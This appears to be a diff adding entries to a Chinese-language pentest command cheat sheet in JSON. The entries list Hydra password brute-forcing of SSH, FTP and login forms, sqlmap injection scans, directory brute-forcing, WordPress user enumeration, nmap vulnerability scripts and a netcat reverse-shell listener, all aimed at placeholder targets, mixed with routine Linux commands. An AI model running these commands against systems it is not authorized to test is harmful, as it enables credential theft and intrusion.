+        "工具",
+        "Web",
+        "爆破"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "Gobuster 目录爆破",
+      "command": "gobuster dir -u http://target.com -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -t 50",
+      "tags": [
+        "工具",
+        "Web",
+        "爆破"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "Hydra 爆破 POST 表单",
+      "command": "hydra -l admin -P pass.txt target.com http-post-form \"/login:username=^USER^&password=^PASS^:F=Login failed\"",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "Nikto 执行 XSS 和 SQL 漏洞检测",
+      "command": "nikto -h http://target.com -e XSS,SQL",
+      "tags": [
+        "工具",
+        "Web",
+        "漏洞"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "Nikto 执行跨站脚本（XSS）检测",
+      "command": "nikto -h http://target.com -e XSS",
+      "tags": [
+        "工具",
+        "Web",
+        "漏洞"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "Nikto 漏扫工具",
+      "command": "nikto -h http://target.com",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "ffuf 使用字典进行目录爆破",
+      "command": "ffuf -u http://target.com/FUZZ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt",
+      "tags": [
+        "工具",
+        "Web",
+        "爆破"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "使用 Hydra 对 FTP 服务进行密码暴力破解",
+      "command": "hydra -l admin -P pass.txt ftp://target.com",
+      "tags": [
+        "工具",
+        "密码",
+        "破解"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "使用 Hydra 对 SSH 服务进行暴力破解",
+      "command": "hydra -L users.txt -P pass.txt ssh://target.com",
+      "tags": [
+        "工具",
+        "密码",
+        "破解"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "使用 SQLmap 执行更高风险的 SQL 注入测试",
+      "command": "sqlmap --batch --risk=3 --level=5 -u \"http://target.com?id=1\"",
+      "tags": [
+        "工具",
+        "SQL",
+        "注入"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "使用 WPScan 执行 WordPress 插件漏洞扫描",
+      "command": "wpscan --url http://target.com --enumerate vp",
+      "tags": [
+        "工具",
+        "Web",
+        "漏洞"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "使用 dirb 执行目录爆破",
+      "command": "dirb http://target.com /usr/share/wordlists/dirb/big.txt",
+      "tags": [
+        "工具",
+        "Web",
+        "爆破"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "列出 WordPress 插件信息",
+      "command": "wpscan --url http://target.com --enumerate t",
+      "tags": [
+        "工具",
+        "Web",
+        "WordPress"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "列出 WordPress 插件的漏洞",
+      "command": "wpscan --url http://target.com --enumerate p",
+      "tags": [
+        "工具",
+        "Web",
+        "漏洞"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "列出 WordPress 用户信息",
+      "command": "wpscan --url http://target.com --enumerate u",
+      "tags": [
+        "工具",
+        "Web",
+        "WordPress"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "启动 Burp Suite，设置最大内存为 2GB",
+      "command": "burpsuite -Xmx2g",
+      "tags": [
+        "工具",
+        "Web",
+        "设置"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "启动 BurpSuite 代理工具",
+      "command": "burpsuite",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "启动 BurpSuite 设置内存为 2GB",
+      "command": "burpsuite -Xmx2g",
+      "tags": [
+        "工具",
+        "Web",
+        "性能"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "启动 Metasploit 控制台",
+      "command": "msfconsole",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "在 Exploit-DB 搜索 XSS 漏洞利用代码",
+      "command": "searchsploit XSS",
+      "tags": [
+        "工具",
+        "Web",
+        "XSS"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "域名注册信息查询",
+      "command": "whois example.com",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "基于请求文件的 SQL 注入检测",
+      "command": "sqlmap -r req.txt --level=5 --risk=3",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "子域名收集工具",
+      "command": "subfinder -d example.com",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "快速扫描所有端口",
+      "command": "nmap -sS -T4 -p- 192.168.1.1",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "批量探测 HTTP 状态和标题",
+      "command": "httpx -l urls.txt -status -title -ip",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "搜索引擎情报收集",
+      "command": "theHarvester -d example.com -b google",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "敏感目录扫描",
+      "command": "dirsearch -u http://target.com -e php,asp,aspx",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "服务版本探测与操作系统识别",
+      "command": "nmap -sV -A 192.168.1.1",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "查找 WordPress 相关漏洞",
+      "command": "searchsploit wordpress",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "检测 HTTP 服务相关的漏洞",
+      "command": "nmap -p 80,443 --script http-vuln* 192.168.1.1",
+      "tags": [
+        "工具",
+        "Web",
+        "漏洞"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "漏洞探测脚本扫描",
+      "command": "nmap --script vuln 192.168.1.1",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "漏洞搜索数据库命令",
+      "command": "exploitdb",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "目录爆破工具 ffuf",
+      "command": "ffuf -u http://target.com/FUZZ -w dict.txt",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "自动化 SQL 注入测试",
+      "command": "sqlmap -u \"http://target.com/id=1\" --batch",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "设置 BurpSuite 的最大内存为 2GB",
+      "command": "burpsuite -Xmx2g",
+      "tags": [
+        "工具",
+        "Web",
+        "代理"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "识别网站中间件信息",
+      "command": "whatweb http://target.com",
+      "tags": [
+        "工具",
+        "命令"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "通过代理使用 SQLmap 进行 SQL 注入检测",
+      "command": "sqlmap --proxy http://127.0.0.1:8080 -u \"http://target.com?id=1\" --batch",
+      "tags": [
+        "工具",
+        "SQL",
+        "代理"
+      ]
+    },
+    {
+      "category": "工具命令",
+      "title": "通过代理运行 SQLmap 进行 SQL 注入测试",
+      "command": "sqlmap -u \"http://target.com?id=1\" --batch --proxy http://127.0.0.1:8080",
+      "tags": [
+        "工具",
+        "SQL",
+        "代理"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "Ping 扫描指定子网中的所有主机",
+      "command": "nmap -sP 192.168.0.0/24",
+      "tags": [
+        "网络",
+        "扫描"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "使用 gzip 压缩文件",
+      "command": "gzip test.txt",
+      "tags": [
+        "文件",
+        "压缩"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "使用 netcat 启动反向 shell 监听",
+      "command": "nc -lvnp 4444",
+      "tags": [
+        "网络",
+        "监听"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "使用 tcpdump 捕获 80 端口的流量",
+      "command": "tcpdump -i eth0 port 80",
+      "tags": [
+        "网络",
+        "流量分析"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "修改文件权限为可执行",
+      "command": "chmod 755 test.sh",
+      "tags": [
+        "文件",
+        "权限"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "创建 SSH 本地端口转发",
+      "command": "ssh -L 8080:localhost:80 user@remotehost",
+      "tags": [
+        "网络",
+        "隧道"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "卸载磁盘",
+      "command": "umount /mnt/data",
+      "tags": [
+        "文件",
+        "卸载"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "发送 HTTP 请求并显示响应头部",
+      "command": "curl -I http://example.com",
+      "tags": [
+        "网络",
+        "请求"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "启动 Wireshark 并捕获 HTTP 流量",
+      "command": "wireshark -k -Y 'http'",
+      "tags": [
+        "网络",
+        "流量分析"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "实时查看网络接口流量",
+      "command": "iftop",
+      "tags": [
+        "网络",
+        "流量监控"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "将内容写入文件",
+      "command": "echo 'Hello, World!' > test.txt",
+      "tags": [
+        "文件",
+        "操作"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "将目录打包成 tar 文件",
+      "command": "tar -cvf backup.tar /path/to/directory",
+      "tags": [
+        "文件",
+        "备份"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "挂载磁盘到指定目录",
+      "command": "mount /dev/sdb1 /mnt/data",
+      "tags": [
+        "文件",
+        "挂载"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "显示当前主机名",
+      "command": "hostname",
+      "tags": [
+        "系统",
+        "网络"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "显示当前用户的 ID 信息",
+      "command": "id",
+      "tags": [
+        "系统",
+        "用户"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "显示当前登录用户",
+      "command": "echo $USER",
+      "tags": [
+        "系统",
+        "用户"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "显示当前系统日期和时间",
+      "command": "date",
+      "tags": [
+        "系统",
+        "时间"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "显示系统的负载信息",
+      "command": "uptime",
+      "tags": [
+        "系统",
+        "监控"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "更改文件所有者和组",
+      "command": "chown user:group test.txt",
+      "tags": [
+        "文件",
+        "权限"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "查找所有 .log 文件",
+      "command": "find / -name '*.log'",
+      "tags": [
+        "文件",
+        "查找"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "查看 80 端口的连接状态",
+      "command": "netstat -anp | grep :80",
+      "tags": [
+        "网络",
+        "状态查看"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "查看内存使用情况",
+      "command": "free -m",
+      "tags": [
+        "系统",
+        "内存"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "查看占用 80 端口的进程",
+      "command": "lsof -i :80",
+      "tags": [
+        "进程",
+        "端口"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "查看当前的路由表",
+      "command": "route -n",
+      "tags": [
+        "网络",
+        "路由"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "查看当前的防火墙规则",
+      "command": "iptables -L",
+      "tags": [
+        "网络",
+        "防火墙"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "查看正在运行的 Apache 进程",
+      "command": "ps aux | grep apache2",
+      "tags": [
+        "进程",
+        "查看"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "查看磁盘空间使用情况",
+      "command": "df -h",
+      "tags": [
+        "磁盘",
+        "查看"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "查看系统运行时间",
+      "command": "uptime",
+      "tags": [
+        "系统",
+        "诊断"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "查询域名的 DNS 记录",
+      "command": "dig example.com",
+      "tags": [
+        "网络",
+        "DNS"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "测试与目标主机的连接",
+      "command": "ping -c 4 8.8.8.8",
+      "tags": [
+        "网络",
+        "测试"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "终止指定进程",
+      "command": "kill -9 1234",
+      "tags": [
+        "进程",
+        "管理"
+      ]
+    },
+    {
+      "category": "其他命令",
+      "title": "追踪数据包到达目标的路由路径",
+      "command": "traceroute example.com",
+      "tags": [
+        "网络",
+        "诊断"
+      ]
+    }
+  ]
+}
